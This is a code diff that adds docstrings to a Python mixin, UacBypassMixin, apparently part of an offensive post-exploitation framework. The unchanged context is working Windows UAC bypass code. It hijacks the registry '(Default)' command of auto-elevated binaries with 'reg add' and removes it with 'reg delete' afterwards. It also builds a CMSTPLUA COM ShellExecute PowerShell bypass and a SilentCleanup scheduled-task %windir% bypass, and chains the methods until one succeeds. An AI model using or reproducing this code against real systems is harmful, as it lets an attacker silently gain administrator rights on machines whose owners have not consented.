@@ -57,20 +57,25 @@ class UacBypassMixin(WindowsSessionMixin):
     """UAC-specific helpers built on generic Windows session operations."""
 
     def uac_execute(self, command: str, timeout: int = 10) -> str:
+        """Run a command through :meth:`WindowsSessionMixin.win_execute`."""
         return self.win_execute(command, timeout=timeout)
 
     def uac_require_windows(self) -> bool:
+        """Ensure session is Windows before bypass attempts."""
         return self.win_require_windows()
 
     def uac_is_admin(self) -> bool:
+        """Return whether the session already has admin context."""
         return self.win_is_admin()
 
     @staticmethod
     def uac_reg_ok(text: str) -> bool:
+        """Detect successful ``reg add`` output (EN/FR locales)."""
         t = (text or "").lower()
         return "successfully" in t or "réussi" in t or "opération réussie" in t
 
     def uac_write_reg_command(self, reg_key: str, command: str, *, delegate_execute: bool = False) -> bool:
+        """Hijack a registry ``(Default)`` command for auto-elevated binaries."""
         data = command.replace('"', r"\"")
         r1 = self.uac_execute(f'reg add "{reg_key}" /d "{data}" /f', timeout=5)
         if not self.uac_reg_ok(r1):
@@ -87,6 +92,7 @@ class UacBypassMixin(WindowsSessionMixin):
         return True
 
     def uac_delete_registry_tree(self, path: str) -> None:
+        """Remove a hijacked registry key after exploitation."""
         self.uac_execute(f'reg delete "{path}" /f', timeout=5)
 
     def uac_run_hijack(
@@ -99,6 +105,7 @@ class UacBypassMixin(WindowsSessionMixin):
         delegate_execute: bool = False,
         wait: float = 3.0,
     ) -> bool:
+        """Write hijack, run ``trigger``, sleep, and clean ``cleanup_paths``."""
         if not self.uac_write_reg_command(reg_key, command, delegate_execute=delegate_execute):
             print_error("Registry hijack failed.")
             return False
@@ -110,17 +117,20 @@ class UacBypassMixin(WindowsSessionMixin):
         return True
 
     def uac_default_command(self) -> str:
+        """Module ``command`` option or empty string."""
         opt = getattr(self, "command", None)
         val = opt.value if hasattr(opt, "value") else opt
         return str(val or "").strip()
 
     def uac_prepare_elevated_command(self) -> str:
+        """Command to run elevated, defaulting to ``cmd.exe``."""
         cmd = self.uac_default_command()
         if cmd:
             return cmd
         return "cmd.exe"
 
     def uac_bypass_cmstplua(self, command: str) -> bool:
+        """UAC bypass via CMSTPLUA COM ``ShellExecute``."""
         escaped = command.replace('"', '`"')
         ps = (
             f'powershell -Command "$t = [System.Activator]::CreateInstance('
@@ -132,6 +142,7 @@ class UacBypassMixin(WindowsSessionMixin):
         return True
 
     def uac_bypass_silentcleanup_windir(self, command: str) -> bool:
+        """Bypass via SilentCleanup scheduled task and ``%windir%`` manipulation."""
         check = self.uac_execute(
             f'schtasks /query /tn "{SILENT_CLEANUP_TASK}" /fo LIST',
             timeout=8,
@@ -150,6 +161,7 @@ class UacBypassMixin(WindowsSessionMixin):
         return True
 
     def uac_run_chain(self, steps: list[tuple[str, Callable[[], bool]]]) -> bool:
+        """Try bypass callables in order until one returns ``True``."""
         for name, func in steps:
             print_status(f"Trying {name}...")
             try:
